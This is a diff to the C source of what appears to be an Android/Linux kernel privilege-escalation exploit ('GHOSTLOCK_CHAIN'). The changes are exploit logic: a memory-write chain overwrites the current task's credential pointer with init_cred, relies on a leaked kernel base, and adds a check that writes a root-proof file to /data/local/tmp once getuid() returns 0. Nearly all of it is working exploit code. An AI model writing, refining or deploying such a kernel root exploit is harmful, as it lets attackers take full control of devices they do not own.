@@ -604,17 +604,12 @@ static void slide_chain_feed(uint64_t v) {
     /* write phases: the readback is meaningless (the boot_id slot is not
      * the target), so advance unconditionally */
     if (step == 4) {
-      /* the real_cred write landed; arm the cred write */
-      slide_chain_wp = slide_chain_task + CHAIN_CRED_OFF - 8;
-      slide_chain_phase = 5;
-      pr_success("slide CHAIN WRITE real_cred task=%016llx at=%016llx\n",
-                 (unsigned long long)slide_chain_task,
-                 (unsigned long long)slide_chain_wp);
-    } else {
-      slide_chain_phase = 6;
+      /* the write landed: current_cred() reads task->cred, so this single
+       * store is enough. The parent's getuid() is the verification. */
       pr_success("slide CHAIN WRITE cred task=%016llx at=%016llx\n",
                  (unsigned long long)slide_chain_task,
-                 (unsigned long long)slide_chain_wp);
+                 (unsigned long long)slide_chain_wp + 8);
+      slide_chain_done = 1;
     }
     return;
   }
@@ -644,7 +639,7 @@ static void slide_chain_feed(uint64_t v) {
     if (v == CHAIN_COMM_VAL) {
       pr_success("slide CHAIN exploit task=%016llx\n",
                  (unsigned long long)slide_chain_task);
-      slide_chain_wp = slide_chain_task + CHAIN_REAL_CRED_OFF - 8;
+      slide_chain_wp = slide_chain_task + CHAIN_CRED_OFF - 8;
       slide_chain_phase = 4;
     } else if (v == CHAIN_CHILD_VAL) {
       slide_chain_phase = 2;
@@ -663,7 +658,7 @@ static void slide_chain_feed(uint64_t v) {
                  (unsigned long long)slide_chain_task);
       /* arm the first write BEFORE the fire: the stamp is built by the
        * waiter thread from these values */
-      slide_chain_wp = slide_chain_task + CHAIN_REAL_CRED_OFF - 8;
+      slide_chain_wp = slide_chain_task + CHAIN_CRED_OFF - 8;
       slide_chain_phase = 4;
     } else {
       pr_warning("slide CHAIN parent comm mismatch %016llx\n",
@@ -1770,10 +1765,23 @@ int slide_leak_kernel_base(void) {
               (unsigned long long)slide_slide, pb);
     }
     if (getenv("GHOSTLOCK_CHAIN")) {
-      /* The chain's write phase points our cred at init_cred; the parent
-       * is the task the chain targets, so this is the root proof. */
+      /* The chain's write points our cred at init_cred; the parent is the
+       * task the chain targets, so this is the root proof. */
       pr_success("slide CHAIN parent uid=%d euid=%d gid=%d egid=%d\n",
                  (int)getuid(), (int)geteuid(), (int)getgid(), (int)getegid());
+      if (getuid() == 0) {
+        int rf = open("/data/local/tmp/rootproof", O_CREAT | O_WRONLY |
+                          O_TRUNC, 0644);
+        if (rf >= 0) {
+          char rb[48];
+          int rn = snprintf(rb, sizeof(rb), "uid=%d euid=%d pid=%d\n",
+                            (int)getuid(), (int)geteuid(), (int)getpid());
+          (void)write(rf, rb, (size_t)rn);
+          (void)fsync(rf);
+          close(rf);
+        }
+        pr_success("slide CHAIN ROOT uid=0 proof=/data/local/tmp/rootproof\n");
+      }
     }
     if (changed) {
       /* The served bytes changed: with the buffer payload this is the
